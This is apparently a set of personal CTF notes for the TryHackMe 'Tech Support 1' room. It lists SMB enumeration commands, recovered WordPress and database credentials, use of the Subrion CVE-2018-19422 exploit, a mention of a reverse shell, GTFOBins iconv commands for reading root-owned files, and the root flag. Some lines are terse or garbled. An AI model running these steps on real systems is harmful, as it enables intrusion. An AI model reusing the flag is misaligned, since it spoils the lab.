@@ -1,0 +1,77 @@
+Tech Support 1: TryHackMe:
+
+nano gobuster.dir
+nano nmap.txt
+smbclient -L \\\\$AttackIPv4Address\\
+smbutil view -g //$AttackIPv4Address
+smbclient \\\\$AttackIPv4Address\\websvr
+smbclient.py $AttackIpv4Address
+
+# use websvr
+# ls -al
+# get enter.txt
+# exit
+# ls -al
+# cat enter.txt
+
+- Wordpress Admin Credentials: 
+- admin:7sKvntXdPEJaxazce9PXi24zaFrLiKWCk
+ [cooked with the magical formula]
+
+gobuster dir -u $AttackIPv4Address -w ../wordlists/SecList/common.txt -t 30
+ 
+Convert passwordHash from [Base58, Base32, Base64] in  Cyberchef... 
+-> "Scam2021"
+
+FAILS ...
+
+enumerate /subrion from ipv4 address 
+
+CVE2018-19422 Fellipe Oliveira WEBAPPS 
+ - Source: "https://www.exploit-db.com/exploits/49876"
+-> duplicate python enumeration code from cve2018-19422
+-> Whilst logged in as "./subrion/panel/" admin user, Click on 
+   "./System/System/Setup" and change 
+   $Site_URL="http://$AttackIPv4Address/subrion/", 
+   $AdminDashBoardURL="panel"
+
+nano exploit.py
+
+python3 exploit.py -u http://$AttackIPv4Address/subrion/panel/ 
+-l admin -p Scam2021
+
+$which python
+Reverse Socket Bind Host & Standard pty.spawn('/bin/') 
+reverse shell bind socket host to attacker machine/attacker vm machine 
+- become www-data@TechSupport 
+
+- Wordpress db credentials
+('DB_USER', 'DB_PASSWORD') ('support', 'ImAScammerLOL!123!');
+utf-8 char encoding type defined , 'dbname'='wpdb'
+
+scamsite user
+
+root enumeration via this technique, using root.txt as the password file to read in for gtfobins techniques below...
+--------------------------------------------------------------------------------------------------------------------
+GTFOBINS File : https://gtfobins.github.io/gtfobins/iconv/
+------------------------------------------------------------------------------------------------------------
+
+LFILE=file_to_read
+iconv -f 8859_1 -t 8859_1 "$LFILE"
+SUID
+If the binary has the SUID bit set, it does not drop the elevated privileges and may be abused to access the file system, escalate or maintain privileged access as a SUID backdoor. If it is used to run sh -p, omit the -p argument on systems like Debian (<= Stretch) that allow the default sh shell to run with SUID privileges.
+
+This example creates a local SUID copy of the binary and runs it to maintain elevated privileges. To interact with an existing SUID binary skip the first command and run the program using its original path.
+
+sudo install -m =xs $(which iconv) .
+
+LFILE=file_to_read
+./iconv -f 8859_1 -t 8859_1 "$LFILE"
+Sudo
+If the binary is allowed to run as superuser by sudo, it does not drop the elevated privileges and may be 
+used to access the file system, escalate or maintain privileged access.
+
+LFILE=file_to_read
+./iconv -f 8859_1 -t 8859_1 "$LFILE"
+
+Root flag: 851b8233a8c09400ec20651bd1529bf1ed02790b
